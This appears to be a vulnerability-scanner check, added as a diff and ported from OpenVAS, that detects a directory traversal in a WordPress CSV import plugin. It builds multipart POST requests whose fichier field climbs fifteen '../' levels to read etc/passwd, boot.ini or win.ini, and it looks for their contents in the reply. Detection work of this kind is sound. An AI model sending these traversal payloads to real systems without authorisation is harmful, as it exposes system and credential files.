@@ -1,0 +1,124 @@
+# WordPress XML and CSV Import in Article Content (Import CSV) upload-process.php fichier directory traversal (no CVE)
+#
+# upload-process.php of the plugin reads the file named by the fichier form field (type=url) and prints it, so a value
+# of ../ sequences ending in a system file returns that file (directory traversal).
+#
+# Detection (QoD 75, read-only), for each usual folder (web root, /wordpress, /blog): POST
+# <dir>/wp-content/plugins/xml-and-csv-import-in-article-content/upload-process.php as multipart/form-data with
+# type=url and fichier=(../ x15)<file> (etc/passwd, then boot.ini and windows/win.ini) must return HTTP 200 with a
+# passwd line (root:...:0:0) or the boot.ini / win.ini section. Control: the same POST for a random absent file must
+# carry none of them. The raw request goes through tcp_connect so the body and its length go out unchanged. Only a
+# marker name is recorded, never the file content.
+#
+# Ported from OpenVAS/Greenbone NASL 2016/gb_wordpress_import_csv_dir_trav_vuln.nasl (GPL-2.0-only);
+# improvements: a random-absent-file control and several usual folders.
+uid: b6e5954e-585c-4f78-b431-63d742473e5d
+name: "WordPress XML and CSV Import in Article Content upload-process.php directory traversal"
+description: |
+  The "XML and CSV Import in Article Content" (Import CSV) plugin for WordPress reads the file named by the fichier
+  field of upload-process.php without validation, which lets a remote attacker read files outside the web root.
+
+  This check posts that script under the web root, /wordpress and /blog with type=url and a fichier value made of 15
+  ../ sequences ending in etc/passwd (then boot.ini and windows/win.ini), and reports the plugin when the HTTP 200 reply
+  carries a passwd line (root:...:0:0) or the boot.ini / win.ini section. The same request for a random absent file
+  must carry none of them. Only a marker name is recorded.
+cves: []
+severity: medium
+cvss: 5.0
+category: file-read
+confidence_base: 0.30
+tags: [wordpress, import-csv, directory-traversal, file-read]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: gen
+    action: script
+    store_as: rq
+    code: |
+      let up = "../../../../../../../../../../../../../../../";
+      let b = "---------------------------615182693467738782470537896";
+      let mk = |f| {
+        let body = "--" + b + "\r\nContent-Disposition: form-data; name=\"type\"\r\n\r\nurl\r\n--" + b + "\r\nContent-Disposition: form-data; name=\"fichier\"\r\n\r\n" + up + f + "\r\n--" + b + "\r\nContent-Disposition: form-data; name=\"submit\"\r\n\r\nSubmit Query\r\n--" + b + "--\r\n";
+        #{ body: body, len: strlen(body) }
+      };
+      #{ ctl: mk.call("noctis" + rand_str(10)), pw: mk.call("etc/passwd"), bi: mk.call("boot.ini"), wi: mk.call("windows/win.ini"), ct: "multipart/form-data; boundary=" + b }
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {connected: false, banner: ""}
+    loop:
+      over: ["", "/wordpress", "/blog"]
+      var: bd
+
+  - id: init-pw
+    action: set_var
+    var_name: pw
+    var_value: {connected: false, banner: ""}
+
+  - id: init-bi
+    action: set_var
+    var_name: bi
+    var_value: {connected: false, banner: ""}
+
+  - id: init-wi
+    action: set_var
+    var_name: wi
+    var_value: {connected: false, banner: ""}
+
+  - id: ctl
+    action: tcp_connect
+    port: "{{port}}"
+    send: "POST {{bd}}/wp-content/plugins/xml-and-csv-import-in-article-content/upload-process.php HTTP/1.0\r\nHost: {{target_host}}\r\nContent-Type: {{rq.ct}}\r\nContent-Length: {{rq.ctl.len}}\r\n\r\n{{rq.ctl.body}}"
+    timeout_secs: 15
+    store_as: ctl
+
+  - id: pw
+    action: tcp_connect
+    port: "{{port}}"
+    send: "POST {{bd}}/wp-content/plugins/xml-and-csv-import-in-article-content/upload-process.php HTTP/1.0\r\nHost: {{target_host}}\r\nContent-Type: {{rq.ct}}\r\nContent-Length: {{rq.pw.len}}\r\n\r\n{{rq.pw.body}}"
+    timeout_secs: 15
+    condition: 'ctl.connected && type_of(ctl.banner) == "string" && ereg("^HTTP/1\\.[01] 200", ctl.banner) && !ereg("root:.*:0:0", ctl.banner) && !ereg("\\[boot loader\\]", ctl.banner) && !ereg("\\[fonts\\]", ctl.banner)'
+    store_as: pw
+
+  - id: bi
+    action: tcp_connect
+    port: "{{port}}"
+    send: "POST {{bd}}/wp-content/plugins/xml-and-csv-import-in-article-content/upload-process.php HTTP/1.0\r\nHost: {{target_host}}\r\nContent-Type: {{rq.ct}}\r\nContent-Length: {{rq.bi.len}}\r\n\r\n{{rq.bi.body}}"
+    timeout_secs: 15
+    condition: 'ctl.connected && type_of(ctl.banner) == "string" && ereg("^HTTP/1\\.[01] 200", ctl.banner) && !ereg("root:.*:0:0", ctl.banner) && !ereg("\\[boot loader\\]", ctl.banner) && !ereg("\\[fonts\\]", ctl.banner)'
+    store_as: bi
+
+  - id: wi
+    action: tcp_connect
+    port: "{{port}}"
+    send: "POST {{bd}}/wp-content/plugins/xml-and-csv-import-in-article-content/upload-process.php HTTP/1.0\r\nHost: {{target_host}}\r\nContent-Type: {{rq.ct}}\r\nContent-Length: {{rq.wi.len}}\r\n\r\n{{rq.wi.body}}"
+    timeout_secs: 15
+    condition: 'ctl.connected && type_of(ctl.banner) == "string" && ereg("^HTTP/1\\.[01] 200", ctl.banner) && !ereg("root:.*:0:0", ctl.banner) && !ereg("\\[boot loader\\]", ctl.banner) && !ereg("\\[fonts\\]", ctl.banner)'
+    store_as: wi
+
+  - id: check
+    action: script
+    store_as: res
+    code: |
+      let a = if type_of(pw.banner) == "string" { pw.banner } else { "" };
+      let b = if type_of(bi.banner) == "string" { bi.banner } else { "" };
+      let c = if type_of(wi.banner) == "string" { wi.banner } else { "" };
+      #{ ok: (ereg("^HTTP/1\\.[01] 200", a) && ereg("root:.*:0:0", a)) || (ereg("^HTTP/1\\.[01] 200", b) && ereg("\\[boot loader\\]", b)) || (ereg("^HTTP/1\\.[01] 200", c) && ereg("\\[fonts\\]", c)) }
+
+  - id: report
+    action: match
+    source: res.ok
+    pattern: "^true$"
+    condition: "res.ok"
+    on_match:
+      finding:
+        title: "WordPress Import CSV upload-process.php directory traversal"
+        description: "A POST to upload-process.php with a fichier value made of ../ sequences ending in a system file returned the file content marker, while the same request for a random absent file did not: files outside the web root can be read through the plugin."
+        remediation: "Update or remove the Import CSV plugin; the fichier field must never be used to build a file path."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "POST {{bd}}/wp-content/plugins/xml-and-csv-import-in-article-content/upload-process.php with fichier=(../ x15)<system file> returned a passwd line (root:...:0:0) or the boot.ini / win.ini section; the random-file control did not"
+      stop: true
